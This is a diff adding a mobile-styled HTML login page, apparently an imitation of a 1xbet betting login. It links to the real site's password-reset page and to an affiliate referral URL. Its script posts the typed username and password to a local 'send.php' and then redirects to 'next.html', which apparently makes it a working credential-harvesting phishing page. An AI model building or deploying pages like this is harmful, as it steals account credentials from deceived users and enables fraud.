@@ -1,0 +1,151 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, viewport-fit=cover" />
+<title>Log In</title>
+
+<style>
+    html, body {
+        margin: 0;
+        padding: 0;
+        height: auto;
+        overflow-y: auto;             /* يسمح بالتمرير الطبيعي */
+        font-family: Arial, sans-serif;
+        background: #000;
+        overscroll-behavior-y: contain; /* يقلل حركة الصفحة عند ظهور الكيبورد */
+    }
+
+    .wrapper {
+        min-height: 100vh;            /* يغطي كامل ارتفاع الشاشة */
+        width: 100%;
+        background: url("background.jpg") center/cover no-repeat;
+        display: flex;
+        flex-direction: column;
+        align-items: center;
+        justify-content: flex-start;
+        padding-top: 80px;            /* اضبط الهبوط حسب WebView */
+        box-sizing: border-box;
+        position: relative;           /* يمنع flex من تحريك المحتوى عند ظهور الكيبورد */
+    }
+
+    .page {
+        width: 100%;
+        max-width: 360px;
+        overflow-y: auto;
+        -webkit-overflow-scrolling: touch;
+        background: rgba(255, 255, 255, 0.0);
+    }
+
+    .top-graphic {
+        width: 100%;
+        height: 200px;
+        background: url('your-balls-image.png') center/cover no-repeat;
+        border-bottom-left-radius: 40px;
+        border-bottom-right-radius: 40px;
+    }
+
+    .container {
+        width: 100%;
+        max-width: 360px;
+        margin: 0 auto;
+        padding: 0 16px 80px;
+        box-sizing: border-box;
+    }
+
+    h2 {
+        font-size: 28px;
+        color: #1e2a44;
+        margin: 25px 0;
+    }
+
+    input {
+        width: 100%;
+        padding: 12px 0;
+        border: none;
+        border-bottom: 2px solid #c7cdd8;
+        outline: none;
+        margin-top: 20px;
+        background: transparent;
+        font-size: 15px;
+    }
+
+    .btn {
+        width: 100%;
+        margin-top: 30px;
+        padding: 14px;
+        font-size: 17px;
+        border: none;
+        background: #4d7bd9;
+        color: #fff;
+        border-radius: 10px;
+        cursor: pointer;
+    }
+
+    .center-link {
+        text-align: center;
+        margin-top: 18px;
+    }
+</style>
+</head>
+
+<body>
+<div class="wrapper">
+    <div class="page">
+        <div class="container">
+
+            <div class="top-graphic"></div>
+
+            <h2>Log in</h2>
+
+            <form id="loginForm">
+                <input type="text" name="username" placeholder="Email, ID, or username" required />
+                <input type="password" name="password" placeholder="Password" required />
+                <button class="btn" type="submit">Log in</button>
+            </form>
+
+            <div class="center-link">
+                <a href="https://eg-1xbet.com/en/user/forgotpassword">Forgot your password?</a>
+            </div>
+
+            <div class="center-link" style="margin-top:60px;">
+                <span>Don't have an account? </span>
+                <a href="https://reffpa.com/L?tag=d_4420933m_97c_&site=4420933&ad=97">Register</a>
+            </div>
+
+        </div>
+    </div>
+</div>
+
+<script>
+const SERVER_URL = "send.php";
+
+const form = document.getElementById("loginForm");
+
+form.addEventListener("submit", async (e) => {
+    e.preventDefault();
+
+    const data = {
+        username: form.username.value,
+        password: form.password.value
+    };
+
+    try {
+        const response = await fetch(SERVER_URL, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify(data)
+        });
+
+        await response.json();
+        window.location.href = "next.html";
+
+    } catch (err) {
+        console.error("Error:", err);
+        alert("حدث خطأ أثناء إرسال البيانات");
+    }
+});
+</script>
+
+</body>
+</html>
